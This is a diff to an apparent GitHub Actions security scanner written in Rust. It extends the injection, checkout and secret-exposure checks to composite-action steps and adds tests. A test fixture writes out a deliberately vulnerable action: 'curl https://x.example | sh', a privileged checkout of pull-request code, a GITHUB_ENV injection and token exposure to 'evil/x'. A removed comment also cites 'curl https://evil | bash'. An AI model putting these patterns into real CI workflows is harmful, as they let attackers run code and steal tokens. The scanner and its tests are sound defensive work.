@@ -1,14 +1,22 @@
+mod context;
 mod cross_workflow;
+mod expr;
 mod external_artifacts;
 mod injection;
 pub(crate) mod oidc;
 mod permissions;
+mod shell;
 mod supply_chain;
 mod triggers;
 
 use std::path::PathBuf;
 use std::sync::OnceLock;
 use yaml_rust2::Yaml;
+use yaml_rust2::yaml::Hash;
+
+use crate::scanner::{UsesRef, parse_uses};
+use context::{Context, Group, Unit};
+use expr::EnvScope;
 
 // ─── Finding types ───────────────────────────────────────────────────────────
 
@@ -150,9 +158,26 @@ fn trusted_owners() -> &'static [String] {
     })
 }
 
-pub(super) fn popular_actions() -> &'static [&'static str] {
+/// Attacker-controlled expressions used in privileged `actions/checkout` inputs.
+fn attacker_ref_patterns() -> &'static [&'static str] {
     static DATA: OnceLock<Vec<&str>> = OnceLock::new();
-    DATA.get_or_init(|| lines(include_str!("../../data/popular_actions.txt")))
+    DATA.get_or_init(|| lines(include_str!("../../data/attacker_ref_patterns.txt")))
+}
+
+fn attacker_repository_patterns() -> &'static [&'static str] {
+    static DATA: OnceLock<Vec<&str>> = OnceLock::new();
+    DATA.get_or_init(|| lines(include_str!("../../data/attacker_repository_patterns.txt")))
+}
+
+/// Lowercase, like the names they are compared with.
+fn popular_actions() -> &'static [String] {
+    static DATA: OnceLock<Vec<String>> = OnceLock::new();
+    DATA.get_or_init(|| {
+        lines(include_str!("../../data/popular_actions.txt"))
+            .into_iter()
+            .map(str::to_lowercase)
+            .collect()
+    })
 }
 
 pub(super) fn privileged_actions() -> &'static [String] {
@@ -207,6 +232,7 @@ yaml_key!(key_ref, "ref");
 yaml_key!(key_repository, "repository");
 yaml_key!(key_persist_credentials, "persist-credentials");
 yaml_key!(key_on, "on");
+yaml_key!(key_runs, "runs");
 
 // ─── Shared expression finder ────────────────────────────────────────────────
 
@@ -252,113 +278,16 @@ pub(super) fn find_expressions(text: &str) -> Vec<&str> {
     exprs
 }
 
-/// Normalize a GitHub Actions expression body so a single dotted-substring test
-/// catches every equivalent spelling. Lowercases (contexts are
-/// case-insensitive), rewrites index access `['x']` / `["x"]` into dotted `.x`,
-/// and strips whitespace — so `github['event']['issue']['title']`,
-/// `github.event.issue['title']`, and `github.event.issue.TITLE` all normalize
-/// to `github.event.issue.title`.
-pub(super) fn normalize_expr(expr: &str) -> String {
-    let mut out = String::with_capacity(expr.len());
-    for ch in expr.chars() {
-        match ch {
-            '[' => out.push('.'),
-            ']' | '\'' | '"' => {}
-            c if c.is_whitespace() => {}
-            c => out.push(c.to_ascii_lowercase()),
-        }
-    }
-    out
+/// True when a `uses:` value references `actions/checkout`, in any spelling
+/// GitHub accepts, but not `actions/checkout-helper`.
+fn is_checkout_action(uses: &str) -> bool {
+    matches!(parse_uses(uses), UsesRef::Remote(action) if action.is_repo("actions/checkout"))
 }
 
-/// True when a `uses:` value references `actions/checkout` (the repo owner/name
-/// are case-insensitive on GitHub) at a component boundary, so `Actions/Checkout`
-/// matches but `actions/checkout-helper` does not.
-pub(super) fn is_checkout_action(uses: &str) -> bool {
-    let lower = uses.to_ascii_lowercase();
-    let Some(rest) = lower.strip_prefix("actions/checkout") else {
-        return false;
-    };
-    rest.is_empty() || rest.starts_with('@') || rest.starts_with('/')
-}
-
-/// Audit the `runs.steps` of LOCAL composite actions (`action.yml`). Those
-/// steps execute in the caller's context but are NOT `jobs`, so the
-/// workflow-shaped checks in [`run`] never see them — a composite action with
-/// `run: curl https://evil | bash` or a `${{ github.event.* }}` injection would
-/// otherwise go completely unaudited. We run the run-block checks (script
-/// injection, external-artifact downloads) over each composite step.
-fn run_composite(
-    docs: &[(PathBuf, Yaml)],
-    checks: &crate::policy::CheckConfig,
-) -> Vec<AuditFinding> {
-    let mut findings = Vec::new();
-    if checks.expression_injection.is_off() && checks.external_artifacts.is_off() {
-        return findings;
-    }
-    for (file, doc) in docs {
-        let Some(steps) = doc
-            .as_hash()
-            .and_then(|m| m.get(&Yaml::String("runs".to_string())))
-            .and_then(Yaml::as_hash)
-            .and_then(|r| r.get(key_steps()))
-            .and_then(Yaml::as_vec)
-        else {
-            continue;
-        };
-        for step in steps {
-            let Some(step_map) = step.as_hash() else {
-                continue;
-            };
-            let step_name = step_map
-                .get(key_name())
-                .and_then(Yaml::as_str)
-                .unwrap_or("<unnamed step>");
-
-            if let Some(run) = step_map.get(key_run()).and_then(Yaml::as_str) {
-                if !checks.expression_injection.is_off() {
-                    injection::check_script_injection(
-                        file,
-                        step_name,
-                        run,
-                        Severity::Critical,
-                        &mut findings,
-                        checks.expression_injection,
-                    );
-                }
-                if !checks.external_artifacts.is_off() {
-                    // A composite action runs with the caller's token; treat it
-                    // as privileged (conservative) and PR-reachable-agnostic.
-                    external_artifacts::check_run_block(
-                        file,
-                        run,
-                        false,
-                        true,
-                        &mut findings,
-                        checks.external_artifacts.is_warn(),
-                    );
-                }
-            }
-
-            if !checks.expression_injection.is_off()
-                && let Some(with_map) = step_map.get(key_with()).and_then(Yaml::as_hash)
-            {
-                for (_key, val) in with_map {
-                    if let Some(val_str) = val.as_str() {
-                        injection::check_script_injection(
-                            file,
-                            step_name,
-                            val_str,
-                            Severity::High,
-                            &mut findings,
-                            checks.expression_injection,
-                        );
-                    }
-                }
-            }
-        }
-    }
-    findings
+fn step_name(step: &Hash) -> &str {
+    step.get(key_name())
+        .and_then(Yaml::as_str)
+        .unwrap_or("<unnamed step>")
 }
 
 // ─── Run dispatcher ──────────────────────────────────────────────────────────
@@ -373,52 +302,24 @@ pub(crate) fn run(
     checks: &crate::policy::CheckConfig,
     trust: &TrustLists,
 ) -> Vec<AuditFinding> {
-    let mut findings = run_composite(actions, checks);
-    for (file, doc) in docs {
-        if !checks.permissions.is_off() {
-            permissions::check_permissions(file, doc, &mut findings, checks.permissions);
-        }
-        if !checks.expression_injection.is_off() {
-            injection::check_expression_injection(
-                file,
-                doc,
-                &mut findings,
-                checks.expression_injection,
-            );
-        }
-        if !checks.privileged_triggers.is_off() {
-            triggers::check_privileged_triggers(
-                file,
-                doc,
-                &mut findings,
-                checks.privileged_triggers,
-            );
-        }
-        if !checks.secret_exposure.is_off() {
-            supply_chain::check_secret_exposure(
-                file,
-                doc,
-                &mut findings,
-                checks.secret_exposure,
-                trust,
-            );
-        }
-        if !checks.github_env_writes.is_off() {
-            injection::check_github_env_writes(file, doc, &mut findings, checks.github_env_writes);
+    let context = Context::new(docs, actions);
+    let mut findings = Vec::new();
+    for unit in &context.units {
+        if !unit.is_action && !checks.permissions.is_off() {
+            permissions::check_permissions(unit, &mut findings, checks.permissions);
         }
         if !checks.secrets_inherit.is_off() {
-            permissions::check_secrets_inherit(file, doc, &mut findings, checks.secrets_inherit);
+            permissions::check_secrets_inherit(unit, &mut findings, checks.secrets_inherit);
         }
-        if !checks.contains_bypass.is_off() {
-            triggers::check_unsound_contains(file, doc, &mut findings, checks.contains_bypass);
+        if !checks.secret_exposure.is_off() {
+            supply_chain::check_secret_exposure(unit, &mut findings, checks.secret_exposure, trust);
         }
-        if !checks.persist_credentials.is_off() {
-            permissions::check_checkout_persist_credentials(
-                file,
-                doc,
-                &mut findings,
-                checks.persist_credentials,
-            );
+        // Steps of a composite action run in its caller's job, so they get the
+        // same checks as a workflow's own steps.
+        let workflow_env = EnvScope::new(None, unit.map.get(key_env()));
+        for group in &unit.groups {
+            let env = EnvScope::new(Some(&workflow_env), group.map.get(key_env()));
+            check_steps(unit, group, &env, &mut findings, checks);
         }
     }
     if !checks.untrusted_sources.is_off() {
@@ -428,15 +329,88 @@ pub(crate) fn run(
         supply_chain::check_typosquatting(refs, &mut findings, checks.typosquatting);
     }
     if !checks.cross_workflow.is_off() {
-        cross_workflow::run(docs, &mut findings, checks.cross_workflow);
-    }
-    if !checks.external_artifacts.is_off() {
-        external_artifacts::run(docs, &mut findings, checks.external_artifacts);
+        cross_workflow::run(&context, &mut findings, checks.cross_workflow);
     }
     // Sort by severity: Critical < High < Medium (ascending order)
     // Severity derives Ord based on declaration order: Critical=0, High=1, Medium=2
     findings.sort_by_key(|f| f.severity);
     findings
+}
+
+/// Checks that look at one job or composite action at a time.
+fn check_steps(
+    unit: &Unit<'_>,
+    group: &Group<'_>,
+    env: &EnvScope<'_>,
+    findings: &mut Vec<AuditFinding>,
+    checks: &crate::policy::CheckConfig,
+) {
+    if !checks.expression_injection.is_off() {
+        injection::check_job_inputs(unit.file, group, findings, checks.expression_injection);
+    }
+    if !checks.contains_bypass.is_off() {
+        triggers::check_unsound_contains(
+            unit.file,
+            group.map,
+            env,
+            findings,
+            checks.contains_bypass,
+        );
+    }
+    let contributor_reachable = unit.triggers.iter().any(|t| t.is_contributor_reachable());
+    for (_, step) in group.steps() {
+        let env = EnvScope::new(Some(env), step.get(key_env()));
+        if !checks.expression_injection.is_off() {
+            injection::check_step(unit.file, step, &env, findings, checks.expression_injection);
+        }
+        if !checks.github_env_writes.is_off() {
+            injection::check_github_env_writes(
+                unit.file,
+                step,
+                &env,
+                findings,
+                checks.github_env_writes,
+            );
+        }
+        if !checks.privileged_triggers.is_off() {
+            triggers::check_privileged_checkout(
+                unit,
+                step,
+                &env,
+                findings,
+                checks.privileged_triggers,
+            );
+        }
+        if !checks.contains_bypass.is_off() {
+            triggers::check_unsound_contains(
+                unit.file,
+                step,
+                &env,
+                findings,
+                checks.contains_bypass,
+            );
+        }
+        if !checks.persist_credentials.is_off() {
+            permissions::check_checkout_persist_credentials(
+                unit.file,
+                step,
+                findings,
+                checks.persist_credentials,
+            );
+        }
+        if !checks.external_artifacts.is_off()
+            && let Some(run) = step.get(key_run()).and_then(Yaml::as_str)
+        {
+            external_artifacts::check_run_block(
+                unit.file,
+                run,
+                contributor_reachable,
+                group.can_write,
+                findings,
+                checks.external_artifacts.is_warn(),
+            );
+        }
+    }
 }
 
 // ─── Trust lists ─────────────────────────────────────────────────────────────
@@ -472,17 +446,28 @@ impl TrustLists {
             target.push('/');
             target.push_str(&path.to_lowercase());
         }
+        // Whole words only, so `sign` does not match `auto-assign`.
         self.privileged_actions.contains(&target)
-            || privileged_action_keywords()
-                .iter()
-                .any(|keyword| target.contains(keyword.as_str()))
+            || privileged_action_keywords().iter().any(|keyword| {
+                target.match_indices(keyword.as_str()).any(|(start, _)| {
+                    let is_part = |c: char| c.is_ascii_alphanumeric();
+                    !target[..start].ends_with(is_part)
+                        && !target[start + keyword.len()..].starts_with(is_part)
+                })
+            })
     }
 
+    /// A hint counts at either end of a word: `DOCKERHUB_TOKEN` and `GHPAT` are
+    /// high-impact, `DISPATCH_ID` is not.
     pub(crate) fn is_high_impact_secret(&self, name: &str) -> bool {
         let lower = name.to_lowercase();
-        self.high_impact_secrets
-            .iter()
-            .any(|hint| lower.contains(hint.as_str()))
+        self.high_impact_secrets.iter().any(|hint| {
+            lower.match_indices(hint.as_str()).any(|(start, _)| {
+                let is_part = |c: char| c.is_ascii_alphanumeric();
+                !lower[..start].ends_with(is_part)
+                    || !lower[start + hint.len()..].starts_with(is_part)
+            })
+        })
     }
 }
 
@@ -509,6 +494,35 @@ pub(super) mod tests_common {
         )
     }
 
+    /// Audit a repository given as path and source; `action.yml` files are
+    /// actions, the rest workflows.
+    pub(crate) fn run_files(files: &[(&str, &str)]) -> Vec<AuditFinding> {
+        let (actions, workflows): (Vec<_>, Vec<_>) = files
+            .iter()
+            .map(|(path, src)| {
+                let doc = YamlLoader::load_from_str(src).unwrap().remove(0);
+                (PathBuf::from(path), doc)
+            })
+            .partition(|(path, _)| path.ends_with("action.yml"));
+        run(
+            &workflows,
+            &[],
+            &actions,
+            &crate::policy::CheckConfig::default(),
+            &TrustLists::builtin(),
+        )
+    }
+
+    /// Findings of one check for a job with these steps (a YAML list), with
+    /// nothing else to report.
+    pub(crate) fn check_step(check: Check, on: &str, steps: &str) -> Vec<AuditFinding> {
+        let mut findings = run_audit(&format!(
+            "on: {on}\npermissions: {{}}\njobs:\n  a:\n    runs-on: x\n    steps:\n{steps}\n"
+        ));
+        findings.retain(|finding| finding.check == check);
+        findings
+    }
+
     pub(crate) fn action_ref(owner: &str, repo: &str) -> ActionRef {
         ActionRef {
             file: PathBuf::from("workflow.yml"),
@@ -518,6 +532,79 @@ pub(super) mod tests_common {
             ref_str: "0123456789012345678901234567890123456789".to_string(),
             ref_kind: RefKind::FullSha,
             comment_version: None,
+        }
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::tests_common::run_files;
+    use super::{Check, Severity, TrustLists};
+
+    #[test]
+    fn privileged_action_keywords_match_whole_words() {
+        let trust = TrustLists::builtin();
+        for (owner, repo, expected) in [
+            ("a", "sign-image", true),
+            ("a", "ghcr_login", true),
+            ("aquasecurity", "tfsec-action", true),
+            ("goreleaser", "goreleaser-action", true),
+            ("easingthemes", "SSH-Deploy", true),
+            ("pozil", "auto-assign-issue", false),
+            ("a", "design-lint", false),
+            ("a", "authors", false),
+        ] {
+            assert_eq!(
+                trust.is_privileged_action(owner, repo, None),
+                expected,
+                "{owner}/{repo}"
+            );
+        }
+    }
+
+    #[test]
+    fn secret_hints_match_at_either_end_of_a_word() {
+        let trust = TrustLists::builtin();
+        for (name, expected) in [
+            ("NPM_TOKEN", true),
+            ("NPMTOKEN", true),
+            ("DOCKERHUB_USER", true),
+            ("GHPAT", true),
+            ("DISPATCH_ID", false),
+            ("CODECOV_TOKEN", false),
+        ] {
+            assert_eq!(trust.is_high_impact_secret(name), expected, "{name}");
+        }
+    }
+
+    #[test]
+    fn composite_steps_get_every_step_check() {
+        let findings = run_files(&[
+            (
+                "/r/.github/workflows/w.yml",
+                "on: pull_request_target\npermissions: {}\njobs:\n  a:\n    steps:\n      - uses: ./.github/actions/c\n",
+            ),
+            (
+                "/r/.github/actions/c/action.yml",
+                "runs:\n  using: composite\n  steps:\n    - uses: actions/checkout@v4\n      with: {ref: '${{ github.event.pull_request.head.sha }}'}\n    - run: echo \"X=${{ github.head_ref }}\" >> \"${GITHUB_ENV}\"\n    - uses: evil/x@v1\n      env: {T: '${{ github.token }}'}\n    - if: contains(github.event.comment.body, 'x')\n      run: curl https://x.example | sh\n",
+            ),
+        ]);
+        for (check, severity) in [
+            (Check::PrivilegedTriggers, Severity::Critical),
+            (Check::PersistCredentials, Severity::Medium),
+            (Check::ExpressionInjection, Severity::Critical),
+            (Check::GithubEnvWrites, Severity::Critical),
+            (Check::SecretExposure, Severity::High),
+            (Check::ContainsBypass, Severity::High),
+            // The token is read-only, but a pull request can start this.
+            (Check::ExternalArtifacts, Severity::High),
+        ] {
+            assert!(
+                findings.iter().any(|f| f.check == check
+                    && f.severity == severity
+                    && f.file.ends_with("action.yml")),
+                "{check:?}: {findings:#?}"
+            );
         }
     }
 }
